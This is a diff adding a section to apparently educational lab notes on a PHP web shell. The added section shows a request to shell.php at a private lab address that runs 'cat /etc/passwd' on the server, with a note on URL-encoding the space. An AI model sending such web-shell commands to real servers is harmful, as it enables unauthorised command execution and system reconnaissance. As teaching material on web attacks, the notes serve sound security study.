@@ -66,3 +66,12 @@ Runs `system('whoami')` on the server
 Returns the output to the browser
 
 
+### Use the php webshell to execute the "cat /etc/passwd" command
+
+```bash
+http://172.16.50.3/shell.php?cmd=cat%20/etc/passwd
+```
+
+* `%20` is URL encoding for a space character 
+
+<img width="786" height="208" alt="image" src="https://github.com/user-attachments/assets/1f5c2bc5-141d-4d10-bdfc-1e6c26df1c4e" />
